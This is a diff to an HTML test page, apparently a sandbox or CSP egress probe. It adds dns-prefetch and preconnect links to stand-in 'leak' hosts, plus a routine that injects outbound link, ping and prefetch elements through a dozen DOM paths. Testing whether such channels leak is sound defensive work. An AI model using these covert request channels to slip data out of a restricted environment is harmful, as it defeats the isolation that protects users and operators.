@@ -1,4 +1,6 @@
 <!doctype html><meta name="viewport" content="width=device-width"><title>running</title>
+<link rel="dns-prefetch" href="https://dory-leak-static.example.com"><LINK
+rel=preconnect href=https://dory-leak-static2.example.com>
 <style>body{font:13px sans-serif;padding:12px;margin:0}.bad{color:#b3261e;font-weight:700}</style>
 <h3>Hostile page</h3><p>Every way out I know, tried from five places.</p><pre id="log"></pre>
 <script id="kit" type="text/plain">
@@ -28,6 +30,20 @@ if(!W)Object.assign(T,{
  picture:()=>{const i=new Image();const p=ev(i,"load",["error"]);i.src="https://"+H("img");return p},
  style:()=>{const l=document.createElement("link");l.rel="stylesheet";const p=ev(l,"load",["error"]);l.href="https://"+H("css");document.documentElement.append(l);return p},
  lookUp:()=>{for(const rel of ["dns-prefetch","preconnect","prefetch","preload","modulepreload","prerender","icon","manifest"]){const l=document.createElement("link");l.rel=rel;l.href="https://"+H(rel);if(rel==="preload")l.as="image";document.head.append(l)}return "watched"},
+ textLinks:()=>{const h=n=>'<link rel="dns-prefetch" href="https://'+H("text"+n)+'">',b=document.body||document.documentElement;
+  try{const d=document.createElement("div");d.innerHTML=h(1);b.append(d)}catch(e){}
+  try{b.insertAdjacentHTML("beforeend",h(2))}catch(e){}
+  try{b.append(document.createRange().createContextualFragment(h(3)))}catch(e){}
+  try{b.append(document.adoptNode(new DOMParser().parseFromString(h(4),"text/html").querySelector("link")))}catch(e){}
+  try{b.append(document.adoptNode(new DOMParser().parseFromString('<x:link xmlns:x="http://www.w3.org/1999/xhtml" rel="dns-prefetch" href="https://'+H("xml")+'"/>',"application/xhtml+xml").documentElement))}catch(e){}
+  try{const l=document.createElementNS("http://www.w3.org/1999/xhtml","link");l.rel="dns-prefetch";l.href="https://"+H("ns");b.append(l)}catch(e){}
+  try{const o=document.implementation.createHTMLDocument("");const l=o.createElement("link");l.setAttribute("rel","dns-prefetch");l.setAttribute("href","https://"+H("other"));b.append(document.adoptNode(l))}catch(e){}
+  try{class L extends HTMLLinkElement{};customElements.define("x-link-"+PLACE,L,{extends:"link"});const l=new L();l.rel="dns-prefetch";l.href="https://"+H("custom");b.append(l)}catch(e){}
+  try{const x=new XMLHttpRequest();x.open("GET","data:text/html,"+encodeURIComponent(h(5)));x.responseType="document";x.onload=()=>{try{b.append(document.adoptNode(x.response.querySelector("link")))}catch(e){}};x.send()}catch(e){}
+  try{const a=document.createElement("a");a.href="https://"+H("anchor");a.textContent="x";a.ping="https://"+H("ping");b.append(a)}catch(e){}
+  try{const f=document.createElement("template");f.innerHTML=h(6);b.append(f.content.cloneNode(true))}catch(e){}
+  try{const f=document.createElement("iframe");b.append(f);const l=f.contentDocument.createElement("link");l.rel="dns-prefetch";l.href="https://"+H("inner");b.append(document.adoptNode(l))}catch(e){}
+  return "watched"},
  rules:()=>{const s=document.createElement("script");s.type="speculationrules";s.textContent=JSON.stringify({prerender:[{source:"list",urls:["https://"+H("rules")]}],prefetch:[{source:"list",urls:["https://"+H("rules")]}]});document.head.append(s);return "watched"},
  font:()=>new FontFace("x","url(https://"+H("font")+")").load(),
  film:()=>{const v=document.createElement("video");const p=ev(v,"loadeddata",["error"]);v.src="https://"+H("video");return p},
